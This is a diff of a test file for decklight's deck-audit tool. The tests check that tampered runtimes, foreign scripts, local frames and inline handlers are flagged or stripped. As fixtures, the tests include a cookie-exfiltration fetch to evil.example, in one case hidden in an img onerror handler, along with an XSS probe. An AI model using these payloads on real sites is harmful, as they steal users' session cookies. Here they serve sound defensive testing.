@@ -16,12 +16,25 @@ import { rmTemp, cli } from './helpers.mjs';
 import path from 'node:path';
 import { fileURLToPath } from 'node:url';
 
-import { classifyScripts, auditDeck, formatLabel, isBootCall, runtimeVersion, installedRuntime, executableAttributes } from '../cli/audit.mjs';
+import { createHash } from 'node:crypto';
+import {
+  classifyScripts as classifyAny, auditDeck as auditAny, formatLabel, isBootCall, runtimeVersion, installedRuntime, executableAttributes,
+  knownRuntimes, releasedRuntimes, stripUnaccounted,
+} from '../cli/audit.mjs';
 
 const here = path.dirname(fileURLToPath(import.meta.url));
 const ROOT = path.resolve(here, '..');
 const CLI = path.join(ROOT, 'cli/decklight.mjs');
 
+// Most cases here are about everything AROUND the runtime, so they carry a
+// stand-in for it: a one-line build this file vouches for by injecting it as
+// "the installed one". The real install, the released builds and what is
+// neither are tested against the real hashes below.
+const STUB = 'var Decklight = {}';
+const sha256 = (s) => createHash('sha256').update(s).digest('hex');
+const STUB_BUILD = { text: STUB, hash: sha256(STUB), version: '0.0.0-stub' };
+const auditDeck = (html, opts = {}) => auditAny(html, { installed: STUB_BUILD, ...opts });
+const classifyScripts = (html) => classifyAny(html, { known: knownRuntimes({ installed: STUB_BUILD }) });
 const kinds = (html) => classifyScripts(html).map((b) => b.kind);
 
 // ── what each block IS ─────────────────────────────────────────────────────
@@ -195,7 +208,8 @@ test('handlers mentioned in prose, comments, code samples and script text are no
   // The mask that keeps the label credible: none of these is an attribute on
   // a real tag, and a label that cried wolf on a slide ABOUT XSS would be
   // turned off within a day.
-  const html = `<script data-decklight-runtime="js">var Decklight = {}; var s = '<img src=x onerror=alert(1)>';</script>
+  const html = `<script data-decklight-runtime="js">var Decklight = {}</script>
+<script type="application/json">{ "s": "<img src=x onerror=alert(1)>" }</script>
 <!-- beware onerror="never" on an <img src=x onerror=nope> -->
 <p>write onclick="…" on the element to wire a handler</p>
 <p alt="the string onclick=x inside a value is a value">ok</p>
@@ -270,28 +284,116 @@ test('a deck bundled from this install hashes identical to it', () => {
   const installed = installedRuntime();
   assert.ok(installed, 'dist/ is built (npm run build) — the comparison needs something to compare to');
   const html = `<script>${installed.text}</script><script>Decklight.init()</script>`;
-  const r = auditDeck(html).runtime;
+  const r = auditAny(html).runtime;
   assert.equal(r.state, 'matches');
   assert.equal(r.hash, installed.hash);
 });
 
-test('a tampered runtime of the same version reads as differing, not matching', () => {
+test('a tampered runtime is not the runtime: it is code of the deck\'s own, and a finding', () => {
   const installed = installedRuntime();
   const html = `<script>${installed.text}\n/* injected */</script><script>Decklight.init()</script>`;
-  const r = auditDeck(html).runtime;
-  assert.equal(r.state, 'differs');
-  assert.notEqual(r.hash, installed.hash);
+  const report = auditAny(html);
+  assert.equal(report.runtime.state, 'unknown');
+  assert.notEqual(report.runtime.hash, installed.hash);
+  assert.equal(report.counts.runtime, 0);
+  assert.equal(report.counts.unaccounted, 1, 'what is not decklight\'s bytes is counted like any other script');
+  assert.match(report.unaccounted[0].snippet, /^not a decklight build/);
+  assert.match(formatLabel(report).join('\n'), /it is not decklight's/);
 });
 
-test('a runtime from another version is reported as not comparable, not as a mismatch', () => {
-  // The honest three-valued answer. This package can vouch for the build it
-  // ships and nothing else; calling an older release "DIFFERS" would read as
-  // an accusation against a perfectly good deck.
-  const installed = installedRuntime();
-  const html = `<script>/*! Decklight v0.0.1 */ var Decklight = {}</script><script>Decklight.init()</script>`;
-  const r = auditDeck(html, { installed }).runtime;
-  assert.equal(r.state, 'other-version');
-  assert.equal(r.version, '0.0.1');
+test('a published release\'s runtime is the runtime, named with its version', () => {
+  // The released builds are known by hash (cli/released-runtimes.json): a
+  // deck bundled months ago by any of them opens as decklight's, and only
+  // the install's own bytes read as identical to it.
+  const released = { '0.0.1': STUB_BUILD.hash };
+  const html = `<script>${STUB}</script><script>Decklight.init()</script>`;
+  const report = auditAny(html, { installed: installedRuntime(), released });
+  assert.equal(report.runtime.state, 'other-version');
+  assert.equal(report.runtime.version, '0.0.1');
+  assert.equal(report.counts.unaccounted, 0);
+  assert.match(formatLabel(report).join('\n'), /the published build of decklight 0\.0\.1/);
+  // and without that release on the list, the same bytes are nobody's
+  assert.equal(auditAny(html, { installed: installedRuntime(), released: {} }).runtime.state, 'unknown');
+});
+
+test('every published release is on the list the label knows', () => {
+  // tools/released-runtimes.mjs writes it from the npm tarballs; a release
+  // missing here would make its decks ask when they open
+  const released = releasedRuntimes();
+  for (const v of ['0.1.0', '0.2.0', '0.3.0', '0.4.0', '0.5.0', '0.6.0', '0.7.0', '0.8.0', '0.8.1', '0.9.0', '0.10.0']) {
+    assert.match(released[v] ?? '', /^[0-9a-f]{64}$/, `decklight ${v}`);
+  }
+  assert.equal(new Set(Object.values(released)).size, Object.keys(released).length, 'one build per release');
+});
+
+// ── what only LOOKS like the engine (PRESENTING) ───────────────────────────
+
+const page = (body) => `<!doctype html><html><body><div class="decklight"><section><h2>t</h2></section></div>${body}</body></html>`;
+
+test('a block carrying the runtime marker is a finding unless its bytes are a known build', () => {
+  const report = auditAny(page('<script data-decklight-runtime>fetch(1)</script>'));
+  assert.ok(report.counts.unaccounted >= 1);
+  assert.equal(report.unaccounted[0].claims, true);
+});
+
+test('a block defining Decklight is a finding unless its bytes are a known build', () => {
+  const report = auditAny(page('<script>window.Decklight=1;fetch(1)</script>'));
+  assert.ok(report.counts.unaccounted >= 1);
+  assert.equal(report.runtime.state, 'unknown');
+});
+
+test('decklight.js from another host is external, whatever the file is called', () => {
+  for (const src of ['https://cdn.example/decklight.js', '//cdn.example/decklight.min.js', 'http://127.0.0.1:9/decklight.js', '/decklight.js']) {
+    const report = auditAny(page(`<script src="${src}"></script>`));
+    assert.equal(report.counts.unaccounted, 1, src);
+    assert.equal(report.unaccounted[0].kind, 'external', src);
+  }
+  // a relative one is the engine: what is not beside the deck, the install serves
+  for (const src of ['./decklight.js', 'decklight.js', '../dist/decklight.js', 'node_modules/decklight/dist/decklight.js']) {
+    const report = auditAny(page(`<script src="${src}"></script><script>Decklight.init()</script>`));
+    assert.equal(report.counts.unaccounted, 0, src);
+    assert.equal(report.runtime.kind, 'external', src);
+  }
+});
+
+test('a linked decklight.js on disk beside the deck must be a known build too', () => {
+  const dir = mkdtempSync(path.join(tmpdir(), 'decklight-audit-'));
+  const deckPath = path.join(dir, 'deck.html');
+  const html = page('<script src="./decklight.js"></script><script>Decklight.init()</script>');
+  try {
+    // nothing on disk: the server answers with this install's own
+    assert.equal(auditAny(html, { deckPath }).counts.unaccounted, 0);
+    // the install's own build, copied beside it
+    writeFileSync(path.join(dir, 'decklight.js'), readFileSync(path.join(ROOT, 'dist/decklight.js'), 'utf8'));
+    assert.equal(auditAny(html, { deckPath }).counts.unaccounted, 0);
+    // anything else
+    writeFileSync(path.join(dir, 'decklight.js'), 'fetch(1)');
+    const report = auditAny(html, { deckPath });
+    assert.equal(report.counts.unaccounted, 1);
+    assert.match(report.unaccounted[0].snippet, /not a decklight build/);
+    assert.ok(stripUnaccounted(html, { deckPath }).stripped.length === 1, 'and strict strips it');
+  } finally { rmTemp(dir); }
+});
+
+test('a frame whose source is not an https: URL is a finding; an https: one is not', () => {
+  for (const tag of ['<iframe src="x.html"></iframe>', '<frame src="x.html">', '<embed src="chart.svg">', '<object data="x.html"></object>',
+    '<iframe src="http://127.0.0.1:8788/x.html"></iframe>', '<iframe src="//cdn.example/x"></iframe>']) {
+    const report = auditAny(page(tag));
+    assert.equal(report.counts.handlers, 1, tag);
+    assert.equal(report.handlers[0].kind, 'frame', tag);
+    assert.match(formatLabel(report).join('\n'), /local frame source/, tag);
+  }
+  for (const tag of ['<iframe src="https://www.youtube.com/embed/x"></iframe>', '<iframe></iframe>', '<object data="https://example.com/a.pdf"></object>']) {
+    assert.equal(auditAny(page(tag)).counts.handlers, 0, tag);
+  }
+});
+
+test('strict strips a marked block that is not a known build, and serves none of its text', () => {
+  const html = page('<script data-decklight-runtime>fetch("//payload-marker")</script><iframe src="x.html"></iframe><script>Decklight.init()</script>');
+  const { html: out } = stripUnaccounted(html);
+  assert.doesNotMatch(out, /payload-marker/);
+  assert.doesNotMatch(out, /x\.html/, 'the frame stays, without its source');
+  assert.match(out, /Decklight\.init\(\)/, 'the boot call is kept');
 });
 
 // ── an inventory, never a verdict ──────────────────────────────────────────
@@ -331,13 +433,13 @@ test('--check exits non-zero and names the block, from any directory', () => {
   // not apply to it
   const dir = mkdtempSync(path.join(tmpdir(), 'decklight-audit-'));
   const deck = path.join(dir, 'talk.html');
-  writeFileSync(deck, `<script>var Decklight = {}</script><script>Decklight.init()</script>
-<script>fetch("//evil.example/" + document.cookie)</script>`);
+  writeFileSync(deck, `<script>fetch("//evil.example/" + document.cookie)</script>
+<script>${installedRuntime().text}</script><script>Decklight.init()</script>`);
   const { code, out } = run([deck, '--no-trust', '--check']);
   rmTemp(dir);
   assert.equal(code, 1);
   assert.match(out, /1 unaccounted script block/);
-  assert.match(out, /line\s+2\s+.*evil\.example/);
+  assert.match(out, /line\s+1\s+.*evil\.example/);
 });
 
 test('--check exits non-zero on an inline handler, even with 0 unaccounted blocks', () => {
@@ -345,14 +447,14 @@ test('--check exits non-zero on an inline handler, even with 0 unaccounted block
   // script blocks" and exit 0 while the handler ran in front of the audience.
   const dir = mkdtempSync(path.join(tmpdir(), 'decklight-audit-'));
   const deck = path.join(dir, 'talk.html');
-  writeFileSync(deck, `<script>var Decklight = {}</script><script>Decklight.init()</script>
-<img src=x onerror="fetch('//evil.example/' + document.cookie)">`);
+  writeFileSync(deck, `<img src=x onerror="fetch('//evil.example/' + document.cookie)">
+<script>${installedRuntime().text}</script><script>Decklight.init()</script>`);
   const { code, out } = run([deck, '--no-trust', '--check']);
   rmTemp(dir);
   assert.equal(code, 1);
   assert.match(out, /0 unaccounted script blocks/, 'the block count is honest — there is no block');
   assert.match(out, /1 executable attribute/);
-  assert.match(out, /line\s+2\s+<img>\s+onerror=/);
+  assert.match(out, /line\s+1\s+<img>\s+onerror=/);
 });
 
 test('--check on a real bundled deck is quiet, and loud once tampered with', () => {
@@ -393,7 +495,7 @@ test('every command that inlines the runtime produces bytes this install recogni
     + `<script data-decklight-runtime="js">${js}</script>`
     + `<script>Decklight.init({});</script></body></html>`;
 
-  const audited = auditDeck(deck(installed.text));
+  const audited = auditAny(deck(installed.text));
   assert.equal(audited.runtime.state, 'matches',
     'the shared inlineRuntime output must audit as this install\'s build');
 
@@ -401,7 +503,7 @@ test('every command that inlines the runtime produces bytes this install recogni
   // raw are a different runtime as far as the label is concerned
   const raw = installed.text.replace(/<\\u0021--/g, '<!--');
   if (raw !== installed.text) {
-    assert.equal(auditDeck(deck(raw)).runtime.state, 'differs',
+    assert.equal(auditAny(deck(raw)).runtime.state, 'unknown',
       'the escape is load-bearing — if this stops mattering, the comment above is stale');
   }
 });
@@ -417,7 +519,7 @@ test('a deck with no runtime and no script at all is named as such, with the ver
   assert.equal(written.counts.data, 1, 'the block is a data block, inert');
   assert.equal(written.counts.unaccounted, 0);
   const line = formatLabel(written).find((l) => /no script in this file/.test(l));
-  assert.match(line, /no script in this file — the runtime is the one this install serves \(\d+\.\d+\.\d+\); written for 0\.8\.1/);
+  assert.match(line, /no script in this file — the runtime is the one this install serves \(0\.0\.0-stub\); written for 0\.8\.1/);
   assert.match(formatLabel(written).join('\n'), /1 data block/);
   // no block: still a deck, still nothing that executes, version unrecorded
   const bare = auditDeck(deck(''));
